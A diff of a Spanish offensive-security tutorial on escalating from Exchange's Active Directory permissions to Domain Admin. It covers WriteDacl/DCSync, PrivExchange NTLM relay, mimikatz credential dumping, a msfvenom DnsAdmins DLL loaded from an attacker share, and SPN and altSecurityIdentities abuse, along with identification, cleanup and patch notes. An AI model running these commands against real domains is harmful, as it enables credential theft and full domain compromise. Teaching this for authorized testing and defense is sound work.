@@ -6,9 +6,8 @@ area: Active Directory
 fase: Escalada de privilegios
 fecha: 2026-12-04
 actualizado: 2026-12-09
-resumen: "Cómo Exchange recibe permisos muy amplios en AD al instalarse. Seis técnicas que permiten escalada de privilegios a Domain Admin, y su estado tras los parches: por qué funciona, explotación manual, detección y defensa."
+resumen: "Cómo Exchange recibe permisos muy amplios en AD al instalarse. Seis técnicas que permiten escalada de privilegios a Domain Admin, y su estado tras los parches: por qué funciona, cómo identificarla, explotación manual, limpieza y parches."
 tags: [Active Directory, Kerberos, Escalada de privilegios, DCSync, Exchange]
-publicadas: 1
 ---
 
 En **Active Directory**, cuando hablamos de **Exchange** (normalmente **Microsoft Exchange Server** o su versión en la nube, **Exchange Online**) es la plataforma de correo electrónico, calendario y colaboración de *Microsoft* que se apoya directamente en Active Directory para funcionar.
@@ -176,7 +175,7 @@ Microsoft marcó esa ACE como "Inherit Only" en las CU de febrero de 2019, para 
 
 ## Técnica 2: Organization Management -> control de la OU -> EWP
 
-**Organization Management** es el grupo de más rango de **Exchange**, son como los **Domain Admins** del correo. Su escalada parte de que tienen control total sobre la OU **Microsoft Exchange Security Groups**, donde está **EWP**. Cone eso tiene la capacidad de cambiar los miembros de **EWP** y enlazar con la técnica 1. Además, tiene acceso a cualquier buzón.
+**Organization Management** es el grupo de más rango de **Exchange**, son como los **Domain Admins** del correo. Su escalada parte de que tienen control total sobre la OU **Microsoft Exchange Security Groups**, donde está **EWP**. Con eso tiene la capacidad de cambiar los miembros de **EWP** y enlazar con la técnica 1. Además, tiene acceso a cualquier buzón.
 
 ### Identificación
 
@@ -186,7 +185,7 @@ En **BloodHound** ver si existe una arista `GenericAll`/`Owns` desde `ORGANIZATI
 
 También se puede utilizar el siguiente comando para ver si existe control total sobre la OU que contiene los grupos de **Exchange**:
 
-```Powershell
+```powershell
 $domainDN = (Get-ADDomain).DistinguishedName
 $ou = "OU=Microsoft Exchange Security Groups,$domainDN"
 (Get-Acl "AD:$ou").Access | Where-Object { $_.IdentityReference -match 'Organization Management' } | Format-List IdentityReference,ActiveDirectoryRights,AccessControlType
@@ -206,7 +205,7 @@ bloodyAD --host ACADEMY-EA-DC01 -d inlanefreight.local -u 'Pepe Botella' -p 'pas
 
 ![Añadimos exitosamente el usuario al grupo Organization Management](./images/exchange16.png)
 
-2. Añadir la cuenta al grupo **Exchange Windows Privilege** y seguir explotación de la técnica 1.
+2. Añadir la cuenta al grupo **Exchange Windows Permissions** y seguir explotación de la técnica 1.
 
 ```bash
 bloodyAD --host ACADEMY-EA-DC01 -d inlanefreight.local -u 'Pepe Botella' -p 'password1234!' add groupMember 'CN=Exchange Windows Permissions,OU=Microsoft Exchange Security Groups,DC=INLANEFREIGHT,DC=LOCAL' 'CN=Pepe Botella,CN=Users,DC=INLANEFREIGHT,DC=LOCAL'
@@ -214,7 +213,7 @@ bloodyAD --host ACADEMY-EA-DC01 -d inlanefreight.local -u 'Pepe Botella' -p 'pas
 
 ![Añadimos exitosamente el usuario al grupo EWP](./images/exchange17.png)
 
-Aqui ya seguiriamos con la técnica 1.
+Aquí ya seguiríamos con la técnica 1.
 
 #### Explotación adyacente - Acceso a buzones
 
@@ -248,15 +247,15 @@ Un **Exchange** suele escalar a **Domain Admin** de forma directa por dos motivo
 
 ### Motivo 1 - La cuenta de equipo ya está en EWP
 
-Si eres SYSTEM en el servidor, actúas en la red como su cuenta de equipo (`EXCH01$`), que cuelga de `Exchange Trusted Subsystem` y, a través de él, de **EWP**. Es decir, tienes la capacidad directamente a **WriteDacl** de la técnica 1 sin tocar ningún grupo. Desde SYSTEM, lanzas **DCSync** autenticado como la cuenta de equipo:
+Si eres SYSTEM en el servidor, actúas en la red como su cuenta de equipo (`EXCH01$`), que cuelga de `Exchange Trusted Subsystem` y, a través de él, de **EWP**. Es decir, tienes directamente el **WriteDacl** de la técnica 1 sin tocar ningún grupo. Desde SYSTEM, lanzas **DCSync** autenticado como la cuenta de equipo:
 
 ```bash
-impacket-secretsdump -just-dc-user krbtgt "$DOMAIN/EXCH01\$...@$DC_IP" -hashes :<nthash>
+impacket-secretsdump -just-dc-user krbtgt "$DOMAIN/EXCH01\$@$DC_IP" -hashes :<nthash>
 ```
 
-#### PrivExchange (CVE-2019-0724)
+#### PrivExchange (CVE-2019-0686 y CVE-2019-0724)
 
-Esta vulnerabilidad explotaba justamente eso sin pisar el servidor, de manera que forzaba a **Exchange** a autenticarse contra tu máquina, abusando de la API push de EWS (`pushSubscribe`), y reenviaba, mediante relay, esa autenticación NTLM a un DC por LDAP, hacindose pasar por `EXCH$` para usar su **WriteDacl** y darte **DCSync**.
+Esta vulnerabilidad explotaba justamente eso sin pisar el servidor, de manera que forzaba a **Exchange** a autenticarse contra tu máquina, abusando de la API push de EWS (`pushSubscribe`), y reenviaba, mediante relay, esa autenticación NTLM a un DC por LDAP, haciéndose pasar por `EXCH$` para usar su **WriteDacl** y darte **DCSync**.
 
 ```bash
 impacket-ntlmrelayx -t ldap://$DC_IP --escalate-user $USR
@@ -266,7 +265,7 @@ impacket-ntlmrelayx -t ldap://$DC_IP --escalate-user $USR
 python privexchange.py -ah $ATTACKER_IP $EXCH -u $USR -p $PASS -d $DOMAIN
 ```
 
-Dicha vulnerabilidad está mitigada desde 2019 (por relay firmado de LDAP), pero se puede encontrar en entornos legacy.
+Está mitigada desde las CU de febrero de 2019: Exchange deja de autenticarse con su cuenta de equipo en las notificaciones push y pierde ese WriteDacl (hay que reejecutar `/PrepareAD`). Además, la firma de LDAP y el channel binding cortan el relay. Aun así, se puede encontrar en entornos legacy.
 
 ### Motivo 2 - Credenciales en memoria
 
@@ -274,7 +273,7 @@ OWA/EWS/ActiveSync con auth básica o por formulario reciben la contraseña del 
 
 - Con mimikatz:
 
-```powershell
+```text
 privilege::debug
 sekurlsa::logonpasswords
 ``` 
@@ -285,7 +284,7 @@ sekurlsa::logonpasswords
 pypykatz lsa minidump lsass.dmp
 ```
 
-Con muchos usuarios entrando por OWA, más administradores por RDP al servidor, es muy probable obtener hashes NT (y contraseñas en claro si WDigest está activado)
+Con muchos usuarios entrando por OWA, más administradores por RDP al servidor, es muy probable obtener hashes NT (y contraseñas en claro si WDigest está activado).
 
 ### Obtención de SYSTEM en el Exchange
 
@@ -327,9 +326,9 @@ Con el usuario ya en **DnsAdmins**, se indica al servicio DNS del DC que cargue 
 msfvenom -p windows/x64/exec CMD='net group "Domain Admins" '$USR' /add /domain' -f dll -o evil.dll
 ```
 
-5. Registar la DLL como server-level plugin del DNS
+5. Registrar la DLL como server-level plugin del DNS
 
-```Powershell
+```powershell
 dnscmd $DC_HOST /config /serverlevelplugindll \\$ATTACKER_IP\share\evil.dll
 ```
 
@@ -351,7 +350,7 @@ Para la limpieza hay que quitar la clave del plugin.
 dnscmd $DC_HOST /config /serverlevelplugindll ""
 ```
 
-Volver a reinciar el servicio DNS
+Volver a reiniciar el servicio DNS
 
 ```powershell
 sc.exe \\$DC_HOST stop dns ; sc.exe \\$DC_HOST start dns
@@ -369,7 +368,7 @@ Mitigado en las CU de junio de 2019 (reejecutar /PrepareAD deniega o elimina esa
 
 ## Técnica 5: Public-Information -> SPN -> Kerberoasting
 
-`Exchange Enterprise Servers` (EES) y `Exchange Trusted Subsystem` (ETS) tienen `WriteProperty` sobre el property set **Public-Information**, y ese conjunto incluye el atributo `servicePrincipalName`. Las ACE están tanto en el objeto dominio como en **AdminSDHolder**, asi que alcanza incluso a las cuentas privilegiadas protegidas.
+`Exchange Enterprise Servers` (EES) y `Exchange Trusted Subsystem` (ETS) tienen `WriteProperty` sobre el property set **Public-Information**, y ese conjunto incluye el atributo `servicePrincipalName`. Las ACE están tanto en el objeto dominio como en **AdminSDHolder**, así que alcanza incluso a las cuentas privilegiadas protegidas.
 
 ### Identificación
 
@@ -378,16 +377,16 @@ En la kali con impacket dacledit:
 - ACE de ETS sobre el objeto dominio
 
 ```bash
-impacket-dacledit -action read -principal "Exchange Trusted Subsystem" -target-dn "DC=exchlab,DC=local" "exchlab.local/svc-help:Summer2026!" -dc-ip 10.10.20.10
+impacket-dacledit -action read -principal "Exchange Trusted Subsystem" -target-dn "$DOMAIN_DN" "$DOMAIN/$USR:$PASS" -dc-ip $DC_IP
 ```
 
 - ACE de ETS sobre AdminSDHolder
 
 ```bash
-impacket-dacledit -action read -principal "Exchange Trusted Subsystem" -target-dn "CN=AdminSDHolder,CN=System,DC=exchlab,DC=local" "exchlab.local/svc-help:Summer2026!" -dc-ip 10.10.20.10
+impacket-dacledit -action read -principal "Exchange Trusted Subsystem" -target-dn "CN=AdminSDHolder,CN=System,$DOMAIN_DN" "$DOMAIN/$USR:$PASS" -dc-ip $DC_IP
 ```
 
-En la salida busca un ACE `ACCESS_ALLOWED_OBJECT` con **WriteProperty** y **Object type**: `e48d0154-...(Public-Information)`. Si -principal con el nombre no resuelve, usa el SID del grupo obteniendolo con `nxc ldap ... --groups`.
+En la salida busca un ACE `ACCESS_ALLOWED_OBJECT` con **WriteProperty** y **Object type**: `e48d0154-...(Public-Information)`. Si -principal con el nombre no resuelve, usa el SID del grupo, que puedes obtener con `nxc ldap ... --groups`.
 
 En BloodHound CE (reciente), buscar arista WriteSPN desde **EXCHANGE TRUSTED SUBSYSTEM** / **EXCHANGE ENTERPRISE SERVERS** hacia cuentas del dominio, es justo esta capacidad (escribir el SPN → kerberoasting dirigido).
 
@@ -398,6 +397,8 @@ En BloodHound CE (reciente), buscar arista WriteSPN desde **EXCHANGE TRUSTED SUB
 ```bash
 bloodyAD -u $USR -p $PASS -d $DOMAIN --host $DC_IP set object "CN=AdminObjetivo,..." servicePrincipalName -v "fake/roast1"
 ```
+
+Ojo: `set object` sustituye los SPN que ya tuviera la cuenta. Si tenía alguno, apúntalo antes y pásalo también (un `-v` por valor) para no romper sus servicios.
 
 2. Pedir el TGS y volcarlo
 
@@ -415,11 +416,11 @@ Si es posible fuerza RC4 (etype 23), ya que esos tickets se crackean mucho más 
 
 ### Limpieza
 
-Borrar los *SPN* que hemos añadido.
+Borrar los *SPN* que hemos añadido. Sin `-v`, bloodyAD borra el atributo; si la cuenta tenía SPN propios, vuelve a ponerlos con `-v`.
 
 ```bash
-bloodyAD -u $USR -p $PASS -d $DOMAIN --host $DC_IP set object "CN=AdminObjetivo,..." servicePrincipalName -v ""
-``` 
+bloodyAD -u $USR -p $PASS -d $DOMAIN --host $DC_IP set object "CN=AdminObjetivo,..." servicePrincipalName
+```
 
 ### Notas del parche
 
@@ -427,9 +428,9 @@ Fue mitigado en las CU de junio de 2019 (/PrepareAD deniega/elimina las ACE). La
 
 ## Técnica 6: Public-Information -> altSecurityIdentities
 
-Similar a la técnica 5, donde **EES** y **ETS** tienen `WriteProperty` sobre el property set Public-Information, que además del SPN incluye `altSecurityIdentities`. Este atributo sirve para mapear un certificado a una cuenta. Si se puede escribir sobre una cuenta privilegiada, se asocia un certificado controlado por el atacante y luego iniciar sesión como dicha cuenta via PKINIT.
+Similar a la técnica 5, donde **EES** y **ETS** tienen `WriteProperty` sobre el property set Public-Information, que además del SPN incluye `altSecurityIdentities`. Este atributo sirve para mapear un certificado a una cuenta. Si se puede escribir sobre una cuenta privilegiada, se le asocia un certificado controlado por el atacante y se inicia sesión como dicha cuenta vía PKINIT.
 
-Para ello es necesario, que el dominio use logon con smart card o tenga CAs en el contenedor NTAuth (PKINIT). También, controlar un certificado con su clave privada, emitida por una CA de confianza del bosque. Finalmente, ser miembro de **ETS** o **EES**.
+Para ello es necesario que el dominio use logon con smart card o tenga CAs en el contenedor NTAuth (PKINIT). También, controlar un certificado con su clave privada, emitida por una CA de confianza del bosque. Finalmente, ser miembro de **ETS** o **EES**.
 
 ### Identificación
 
@@ -438,19 +439,19 @@ Para ello es necesario, que el dominio use logon con smart card o tenga CAs en e
 - ACE de ETS sobre el objeto dominio
 
 ```bash
-impacket-dacledit -action read -principal "Exchange Trusted Subsystem" -target-dn "DC=exchlab,DC=local" "exchlab.local/svc-help:Summer2026!" -dc-ip 10.10.20.10
+impacket-dacledit -action read -principal "Exchange Trusted Subsystem" -target-dn "$DOMAIN_DN" "$DOMAIN/$USR:$PASS" -dc-ip $DC_IP
 ```
 
 - ACE de ETS sobre AdminSDHolder
 
 ```bash
-impacket-dacledit -action read -principal "Exchange Trusted Subsystem" -target-dn "CN=AdminSDHolder,CN=System,DC=exchlab,DC=local" "exchlab.local/svc-help:Summer2026!" -dc-ip 10.10.20.10
+impacket-dacledit -action read -principal "Exchange Trusted Subsystem" -target-dn "CN=AdminSDHolder,CN=System,$DOMAIN_DN" "$DOMAIN/$USR:$PASS" -dc-ip $DC_IP
 ```
 
 2. Validación de la PKI operativa (CA en NTAuth + plantilla que se pueda enrolar).
 
 ```bash
-certipy find -u svc-help@exchlab.local -p 'Summer2026!' -dc-ip 10.10.20.10 -stdout
+certipy find -u "$USR@$DOMAIN" -p "$PASS" -dc-ip $DC_IP -stdout
 ```
 
 Busca en la salida: que hay una CA empresarial y que su certificado está en el almacén NTAuth (es lo que habilita PKINIT), y al menos una plantilla enrolable que permita Client Authentication (la User por defecto sirve). Añade -vulnerable para que destaque plantillas abusables.
@@ -460,7 +461,7 @@ Busca en la salida: que hay una CA empresarial y que su certificado está en el 
 - En linux:
 
 ```bash
-ldapsearch -x -H ldap://10.10.20.10 -D 'svc-help@exchlab.local' -w 'Summer2026!' -b "DC=exchlab,DC=local" "(samaccountname=da-admin)" altSecurityIdentities
+ldapsearch -x -H ldap://$DC_IP -D "$USR@$DOMAIN" -w "$PASS" -b "$DOMAIN_DN" "(samaccountname=da-admin)" altSecurityIdentities
 ```
 
 - En Windows:
@@ -480,11 +481,15 @@ X509:<SHA1-PUKEY>9f3b...                           ← hash de la clave pública
 X509:<I>...<SR>0a1b...                             ← issuer + número de serie invertido (fuerte)
 ```
 
-1. Escribir el mapeo con **WriteProp** de **EES**/**ETS**
+1. Escribir el mapeo con **WriteProp** de **EES**/**ETS**. Con el enforcement de KB5014754 un mapeo débil (emisor + asunto) ya no autentica, así que se usa uno fuerte: emisor + número de serie de tu certificado, con los bytes al revés.
 
 ```bash
-bloodyAD -u $USR -p $PASS -d $DOMAIN --host $DC_IP set object "CN=Administrator,CN=Users,$DOMAIN_DN" altSecurityIdentities -v "X509:<I>DC=local,DC=lab,CN=LAB-CA<S>CN=attacker"
+# Número de serie de attacker.crt (el certificado de attacker.pfx) con los bytes al revés
+SERIE=$(openssl x509 -in attacker.crt -noout -serial | cut -d= -f2 | fold -w2 | tac | tr -d '\n')
+bloodyAD -u $USR -p $PASS -d $DOMAIN --host $DC_IP set object "CN=Administrator,CN=Users,$DOMAIN_DN" altSecurityIdentities -v "X509:<I>DC=local,DC=lab,CN=LAB-CA<SR>$SERIE"
 ```
+
+Igual que con los SPN, `set object` sustituye los mapeos que ya hubiera.
 
 2. Autenticarte como la cuenta objetivo con tu cert (PKINIT → TGT) y sacar su hash
 
@@ -494,16 +499,16 @@ certipy auth -pfx attacker.pfx -username administrator -domain $DOMAIN -dc-ip $D
 
 ### Limpieza
 
-Borrar el mapeo que añadiste
+Borrar el mapeo que añadiste (sin `-v`, bloodyAD borra el atributo; si había mapeos propios, vuelve a ponerlos con `-v`)
 
 ```bash
-bloodyAD -u $USR -p $PASS -d $DOMAIN --host $DC_IP set object "CN=Administrator,CN=Users,$DOMAIN_DN" altSecurityIdentities -v ""
+bloodyAD -u $USR -p $PASS -d $DOMAIN --host $DC_IP set object "CN=Administrator,CN=Users,$DOMAIN_DN" altSecurityIdentities
 ```
 
 Y deshacer la pertenencia a ETS/EES en caso de haberse añadido.
 
 ### Notas del parche
 
-No esta parcheado actualmente ya que Exchange debería desplegarse en modo Split Permissions.Ahora bien, como viaja sobre las mismas ACE de Public-Information que la técnica 5, el /PrepareAD de junio de 2019 que deniega esas ACE también la corta. 
+No tiene un parche propio: la defensa es desplegar Exchange en modo Split Permissions. Ahora bien, como viaja sobre las mismas ACE de Public-Information que la técnica 5, el /PrepareAD de junio de 2019 que deniega esas ACE también la corta.
 
-Por encima de todo eso, KB5014754 (mapeos «fuertes») cambia el juego: desde el enforcement de 2025, un mapeo débil (issuer+subject, UPN) ya no vale para autenticar, así que esta vía exige un mapeo fuerte y un certificado con el SID. Comprueba en qué modo están los DC (StrongCertificateBindingEnforcement).
+KB5014754 (mapeos «fuertes») la complica, pero no la elimina: con el enforcement, obligatorio desde septiembre de 2025, los mapeos débiles (emisor + asunto, solo asunto o correo) ya no sirven para autenticar, pero uno fuerte de un certificado tuyo (emisor + número de serie, SKI o hash de la clave pública) sí. SpecterOps documenta este abuso como ESC14. Comprueba en qué modo están los DC (StrongCertificateBindingEnforcement).
